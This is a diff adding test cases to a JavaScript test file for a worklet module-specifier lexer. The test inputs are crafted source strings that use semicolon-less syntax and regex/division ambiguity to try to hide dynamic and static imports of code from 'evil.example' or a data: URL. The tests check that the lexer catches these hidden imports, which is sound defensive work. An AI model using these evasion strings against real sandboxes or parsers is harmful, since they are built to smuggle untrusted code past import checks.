@@ -3768,13 +3768,17 @@ test("Pass 22: worklet ASI lexer, image data: MIME/WHATWG-control/CSS guards, an
       `export {\n  a\n}\nfrom\n"./safe.js"\n/'/; import("data:text/javascript,evil"); //'`,
       `import {\n  a\n}\nfrom\n"./safe.js"\n/'/; import("data:text/javascript,evil"); //'`,
       `import d,\n{\n  a\n}\nfrom\n"./safe.js"\n/'/; import("data:text/javascript,evil"); //'`,
-      // Semicolon-less `export { a }` followed by unrelated top-level tokens must reset `moduleDeclState`
-      // so a later `from` + `"s" / import(...) / 1` is lexed as division (not regex) and dynamic import is caught.
+      `import defer * as ns from "./safe.js"\n/'/; import("data:text/javascript,evil"); //'`,
+      `import source mod from "./safe.js"\n/'/; import("data:text/javascript,evil"); //'`,
+      `import source from "./safe.js"\n/'/; import("data:text/javascript,evil"); //'`,
+      // Semicolon-less `export { a }` followed by unrelated top-level tokens (or same-line division after string)
+      // must lex `/` as division so dynamic `import()` is never swallowed.
       `const a = 1; const from = 1;\nexport { a }\n"sep"\nfrom\n"s" / import("data:text/javascript,evil") / 1`,
       `const a = 1; const from = 1;\nexport { a }\n0\nfrom\n"s" / import("data:text/javascript,evil") / 1`,
       `const a = 1; const from = 1;\nexport { a }\n\`tpl\`\nfrom\n"s" / import("data:text/javascript,evil") / 1`,
       `const a = 1; const from = 1;\nexport { a }\n/re/\nfrom\n"s" / import("data:text/javascript,evil") / 1`,
       `const a = 1; const from = 1; const x = 1;\nexport { a }\nx\nfrom\n"s" / import("data:text/javascript,evil") / 1`,
+      `export { a }\nfrom\n"s" / import("data:text/javascript,evil") / 1`,
     ];
     for (const src of dynPayloads) {
       assert.throws(() => extractWorkletModuleSpecifiers(src), `expected dynamic import rejection for: ${JSON.stringify(src)}`);
@@ -3784,6 +3788,7 @@ test("Pass 22: worklet ASI lexer, image data: MIME/WHATWG-control/CSS guards, an
       `debugger\n/'/; import "https://evil.example/a.js"; //'`,
       `L: for (;;) { break L\n/'/; }\nimport "https://evil.example/b.js"; //'`,
       `import "./safe.js"\n/'/; import "https://evil.example/c.js"; //'`,
+      `import { a }\nfrom "./safe.js"\n/[(]/\nimport "https://evil.example/d.js";`,
     ];
     for (const src of staticPayloads) {
       const specs = extractWorkletModuleSpecifiers(src);
@@ -3791,6 +3796,18 @@ test("Pass 22: worklet ASI lexer, image data: MIME/WHATWG-control/CSS guards, an
         specs.some((s) => s.startsWith("https://evil.example/")),
         `expected evil static specifier extracted for: ${JSON.stringify(src)}, got ${JSON.stringify(specs)}`,
       );
+    }
+
+    // Valid `import defer *` / `import source` declarations followed by a newline RegExp containing
+    // `import("x.js")` must tokenize the RegExp as a regex literal (not division) and succeed.
+    for (const src of [
+      `import defer * as ns from "./safe.js"\n/import("x.js")/.test("ok");`,
+      `import source mod from "./safe.js"\n/import("x.js")/.test("ok");`,
+      `import source from "./safe.js"\n/import("x.js")/.test("ok");`,
+      `export {}\nfrom\n"a" / 2;`,
+    ]) {
+      const specs = extractWorkletModuleSpecifiers(src);
+      assert.ok(specs.length <= 1, `unexpected specifiers for ${JSON.stringify(src)}: ${JSON.stringify(specs)}`);
     }
 
     // Division after member-named keywords (`obj.debugger / 2`, `obj.break / 2`) or newline-separated
